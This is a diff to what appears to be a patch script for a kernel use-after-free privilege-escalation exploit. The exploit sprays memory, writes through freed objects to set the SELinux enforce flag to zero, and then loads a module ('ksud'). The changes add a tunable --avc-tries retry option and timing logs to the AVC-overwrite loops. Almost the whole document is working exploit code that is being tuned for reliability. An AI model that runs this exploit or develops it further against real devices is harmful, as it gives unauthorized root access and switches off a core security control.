@@ -1702,6 +1702,7 @@ static int direct_uaf_write_ex("""
     long avc_mode = 0;   /* 0=newest, 1=allcand, 2=percan, 3=classic */
     long ksud_mode = 0;  /* 0=finit_module, 1=late-load */
     long attempts = 4;
+    long avc_tries = 0;  /* 0=auto: newest 4, percan 2, hybrid 1 */
     struct avc_sched_entry { int mode; int delay_ms; };
     struct avc_sched_entry avc_sched[32];
     int avc_sched_n = 0;
@@ -1759,6 +1760,8 @@ static int direct_uaf_write_ex("""
         }
         else if (!strcmp(argv[i], "--attempts") && i + 1 < argc)
             attempts = atol(argv[++i]);
+        else if (!strcmp(argv[i], "--avc-tries") && i + 1 < argc)
+            avc_tries = atol(argv[++i]);
         else if (!strcmp(argv[i], "--ksud-mode") && i + 1 < argc) {
             char *m = argv[++i];
             if (!strcmp(m, "finit_module")) ksud_mode = 0;
@@ -1858,7 +1861,8 @@ static int direct_uaf_write_ex("""
                 /* newest: target the newest fresh candidate only. */
                 int ci = rep_n - 1 - (round % rep_n);
                 int wfail = 0;
-                int tries = 4;
+                int tries = (avc_tries > 0)
+                    ? (int)avc_tries : (hybrid ? 1 : 4);
 
                 for (int t = 0; t < tries && !avc_ok; t++) {
                     (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,
@@ -1868,12 +1872,21 @@ static int direct_uaf_write_ex("""
                     if (write(go, "R", 1) != 1 ||
                         read_full(st, &enf, sizeof(enf)) != 0)
                         break;
-                    printf("[timing] avc round=%d mode=%s delay=%d "
-                           "elapsed=%ldms try=%d enf=%u cand=%d\n",
-                           round + 1, avc_mode_name(cur_mode), cur_delay,
-                           now_ms() - g_uaf_trigger_ts_ms, t + 1, enf, ci);
-                    printf("[*] avc: newest-cand[%d] try %d enforce=%u\n",
-                           ci, t + 1, enf);
+                    if (tries > 1) {
+                        printf("[timing] avc round=%d mode=%s delay=%d "
+                               "elapsed=%ldms try=%d enf=%u cand=%d\n",
+                               round + 1, avc_mode_name(cur_mode), cur_delay,
+                               now_ms() - g_uaf_trigger_ts_ms, t + 1, enf, ci);
+                        printf("[*] avc: newest-cand[%d] try %d enforce=%u\n",
+                               ci, t + 1, enf);
+                    } else {
+                        printf("[timing] avc round=%d mode=%s delay=%d "
+                               "elapsed=%ldms enf=%u cand=%d\n",
+                               round + 1, avc_mode_name(cur_mode), cur_delay,
+                               now_ms() - g_uaf_trigger_ts_ms, enf, ci);
+                        printf("[*] avc: newest-cand[%d] enforce=%u\n",
+                               ci, enf);
+                    }
                     if (enf == 0) avc_ok = 1;
                 }
                 if (wfail)
@@ -1897,7 +1910,8 @@ static int direct_uaf_write_ex("""
                 }
             } else if (cur_mode == 2) {
                 int wfail = 0;
-                int tries = 2;
+                int tries = (avc_tries > 0)
+                    ? (int)avc_tries : (hybrid ? 1 : 2);
                 int ci0 = rep_n - 1;
                 for (int k = 0; k < rep_n && !avc_ok && !wfail; k++) {
                     int ci = (ci0 - k + rep_n) % rep_n;
@@ -1910,12 +1924,21 @@ static int direct_uaf_write_ex("""
                             break;
                         if (read_full(st, &enf, sizeof(enf)) != 0)
                             break;
-                        printf("[timing] avc round=%d mode=%s delay=%d "
-                               "elapsed=%ldms try=%d enf=%u cand=%d\n",
-                               round + 1, avc_mode_name(cur_mode), cur_delay,
-                               now_ms() - g_uaf_trigger_ts_ms, t + 1, enf, ci);
-                        printf("[*] avc: percan[%d] try %d enforce=%u\n",
-                               ci, t + 1, enf);
+                        if (tries > 1) {
+                            printf("[timing] avc round=%d mode=%s delay=%d "
+                                   "elapsed=%ldms try=%d enf=%u cand=%d\n",
+                                   round + 1, avc_mode_name(cur_mode), cur_delay,
+                                   now_ms() - g_uaf_trigger_ts_ms, t + 1, enf, ci);
+                            printf("[*] avc: percan[%d] try %d enforce=%u\n",
+                                   ci, t + 1, enf);
+                        } else {
+                            printf("[timing] avc round=%d mode=%s delay=%d "
+                                   "elapsed=%ldms enf=%u cand=%d\n",
+                                   round + 1, avc_mode_name(cur_mode), cur_delay,
+                                   now_ms() - g_uaf_trigger_ts_ms, enf, ci);
+                            printf("[*] avc: percan[%d] enforce=%u\n",
+                                   ci, enf);
+                        }
                         if (enf == 0) avc_ok = 1;
                     }
                 }
@@ -2463,7 +2486,7 @@ static int direct_uaf_write_ex("""
         "        \"usage: %s [--spray N] [--spread N MS] [--cpu SPEC] [--syms PATH]\\n\"\n"
         "        \"          [--patch-delay MS] [--avc-mode newest|allcand|percan|classic]\\n\"\n"
         "        \"          [--avc-schedule MODE:ROUNDS[:DELAY],...] [--attempts N]\\n\"\n"
-        "        \"          [--ksud-mode finit_module|late-load]\\n\"\n"
+        "        \"          [--avc-tries N] [--ksud-mode finit_module|late-load]\\n\"\n"
     )
     if text.count(_usage_old) != 1:
         die("usage line not found")
@@ -2679,6 +2702,12 @@ static int parse_cpu_spec(const char *spec, int *mask_out) {
             if (i + 1 >= argc ||
                 parse_long_range(argv[++i], 1, 16, &attempts) != 0) {
                 fprintf(stderr, "[-] invalid --attempts (1..16)\n");
+                return 2;
+            }
+        } else if (!strcmp(argv[i], "--avc-tries")) {
+            if (i + 1 >= argc ||
+                parse_long_range(argv[++i], 0, 16, &avc_tries) != 0) {
+                fprintf(stderr, "[-] invalid --avc-tries (0..16)\n");
                 return 2;
             }
         } else if (!strcmp(argv[i], "--ksud-mode")) {
@@ -2958,6 +2987,7 @@ static int parse_cpu_spec(const char *spec, int *mask_out) {
         "    int avc_max_rounds = (int)attempts;\n"
         "    if (avc_max_rounds < 1) avc_max_rounds = 4;\n"
         "    else if (avc_max_rounds > 16) avc_max_rounds = 16;\n"
+        "    printf(\"[*] avc: max_rounds=%d (--attempts=%ld)\\n\", avc_max_rounds, attempts);\n"
     )
     _new = (
         "    if (direct_uaf_write_syn(R + 0x1c, spray_n, spread_ms) < 0) {\n"
@@ -2978,6 +3008,8 @@ static int parse_cpu_spec(const char *spec, int *mask_out) {
         "        avc_max_rounds = 4;\n"
         "    else if (avc_max_rounds > 16)\n"
         "        avc_max_rounds = 16;\n"
+        "    printf(\"[*] avc: max_rounds=%d (--attempts=%ld) "
+        "avc_tries=%ld (0=auto)\\n\", avc_max_rounds, attempts, avc_tries);\n"
     )
     if text.count(_old) != 1:
         die("avc fsuid/attempts block not found")
@@ -3036,7 +3068,8 @@ static int parse_cpu_spec(const char *spec, int *mask_out) {
         (
             "            } else if (cur_mode == 2) {\n"
             "                int wfail = 0;\n"
-            "                int tries = 2;\n"
+            "                int tries = (avc_tries > 0)\n"
+            "                    ? (int)avc_tries : (hybrid ? 1 : 2);\n"
             "                int ci0 = rep_n - 1;\n"
             "                for (int k = 0; k < rep_n && !avc_ok && !wfail; k++) {\n"
             "                    int ci = (ci0 - k + rep_n) % rep_n;\n"
@@ -3047,7 +3080,8 @@ static int parse_cpu_spec(const char *spec, int *mask_out) {
             "                        sleep_ms_exact(cur_delay);\n",
             "            } else if (cur_mode == 2) {\n"
             "                int wfail = 0;\n"
-            "                int tries = 2;\n"
+            "                int tries = (avc_tries > 0)\n"
+            "                    ? (int)avc_tries : (hybrid ? 1 : 2);\n"
             "                int ci0 = rep_n - 1;\n"
             "                for (int k = 0; k < rep_n && !avc_ok && !wfail; k++) {\n"
             "                    int ci = (ci0 - k + rep_n) % rep_n;\n"
